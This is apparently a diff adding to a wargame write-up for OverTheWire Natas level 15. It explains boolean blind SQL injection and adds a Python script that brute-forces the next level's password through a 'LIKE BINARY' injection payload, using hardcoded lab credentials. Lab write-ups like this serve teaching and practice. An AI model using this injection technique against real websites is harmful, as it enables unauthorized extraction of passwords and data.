@@ -163,5 +163,46 @@ In this level we can see a username option to write and if we type\
 so by this we can say that we are able to get only two out puts \
 either user exists or not, and the vulnerability in this level is Boolean \
 SQL injection, which means we need to figure out the password by brute forcing \
-the entries
+the entries so for that we can use python to try massive no of combiinations\
+and get the password for that i have used the script:
+```
+import requests
+
+
+url = "http://natas15.natas.labs.overthewire.org/"
+
+username = "natas15"
+password = "GB6USCJYJjwLyYhZUNkE1NwDueiTow6g"
+
+characters = "ABCDEFGHHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789"
+
+session = requests.Session()
+session.auth = (username, password)            # Starts the session with the given 
+                                               # Username and password
+found = ""
+
+while True:
+    for char in characters:
+
+        test = found + char
+
+        payload = (                                       # The input used to check the combinations 
+            f'natas16" AND password LIKE BINARY "{test}%' # of the password
+        )
+
+        response = session.get(            # Sends a get request
+            url,
+            params={"username": payload}
+        )
+
+        if "This user exists" in response.text:  # checks the responce
+            found += char
+            print("Found:", found)
+            break
+
+    else:
+        break
+
+print("Recovered password:", found)
+```
 ### The password for natas16 is
